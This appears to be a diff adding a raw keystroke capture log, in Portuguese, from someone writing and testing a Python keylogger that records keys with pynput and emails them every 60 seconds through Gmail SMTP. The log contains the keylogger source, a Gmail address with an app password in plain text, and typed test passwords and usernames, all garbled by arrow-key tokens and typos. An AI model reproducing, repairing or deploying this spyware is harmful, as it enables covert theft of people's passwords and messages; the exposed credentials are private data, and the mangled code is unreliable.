@@ -1,0 +1,77 @@
+ta funcionando hahahah ta[Key.left][Key.left][Key.left][Key.left][Key.left][Key.left][Key.left][Key.left][Key.left][Key.left][Key.left][Key.left][Key.left][Key.left][Key.left][Key.left][Key.right][Key.right][Key.left][Key.left]https[Key.right][Key.left]:;;myacount.google.com;apppasswords
+[Key.right]
+em portugues
+nao mano top    pedindo a resposta em portugues
+   em portugues
+como faz login com senhasd    de a pp
+nao ta aparecendo
+S
+
+
+  pip install secure-smtplib
+keylogger_email.py
+from pynpy ut import keyboard
+import smpi blib     tplib
+from email.mime.text import mimete ext
+from threading import timer
+
+emi   email_origem                                ading import timer
+
+email_origem = "demokey       ryan.miranda7189@gmailc .com
+email_destino = '[Key.right]  "
+senha     a senha_email = "oryf rgsy hump zrso
+
+def enviar  _email  ([Key.right]
+ :
+global log
+if log:
+msg = mimetext(log[Key.right]
+msg["subject[Key.right][Key.right][Key.left][Key.right] = "dados       dados capturados[Key.right][Key.right]
+msg] ["fr  from  [Key.right][Key.right] = email_origem
+msg  [    msg[to[Key.right]= email_destino
+ try:    try:
+server = smtplib.smtp("smtp.gmail.com[Key.right], 587[Key.right]
+server.starttls([Key.right]
+server.login(email_origem, senha_email[Key.right]
+ser   server.send_message(msg[Key.right]
+server.quit([Key.right]
+ except exceptioj n[Key.left][Key.left][Key.left][Key.left][Key.left][Key.left][Key.left][Key.left] e[Key.right][Key.right][Key.right][Key.right][Key.right][Key.right][Key.right][Key.right][Key.right] as e:
+print("erro ao enviar[Key.right], e[Key.right]
+ log = " [Key.right]
+
+timer(60, enviar_email[Key.right].start([Key.right]
+
+]  def omn  n_press(key[Key.right]:
+global log
+try:
+log+= key.char[Key.left][Key.left][Key.left][Key.left][Key.left][Key.left][Key.left] k[Key.right][Key.right][Key.right][Key.right][Key.right][Key.right][Key.right]
+ except attributeerror:
+if key == keyboard.key.space:
+log ++ =- " [Key.right]
+ elif key == keyboard.key; .enter:
+log += "\n[Key.right]
+ elif keyboard.key.backspace:
+log +="[<[Key.right][Key.right]
+ else:
+pass
+   iw  with keyboard.li istener(onpress[Key.left][Key.left][Key.left][Key.left][Key.left]_[Key.right][Key.right][Key.right][Key.right][Key.right]=on_press[Key.right] as listener:
+enviar_email([Key.right]
+listener.join([Key.right]  clear
+
+
+log = " "[Key.right][Key.right]"	
+[Key.right] 	py .\ky eylogger_email,py   .py
+ t[Key.up]
+senha 1234567 user ryanzao miranda2010SS                                             
+ k k k kcleaac
+senha 123456
+
+user ryanzao2010
+Sv 
+tem bok linha brancxa nenhuma mano
+sS
+ t  tt py .\keylogger. _email.py
+senha 123456
+ryanzao 2010 user
+nao retornou erro mas tamnb  bem nao ta chegando no meu email
+chegou
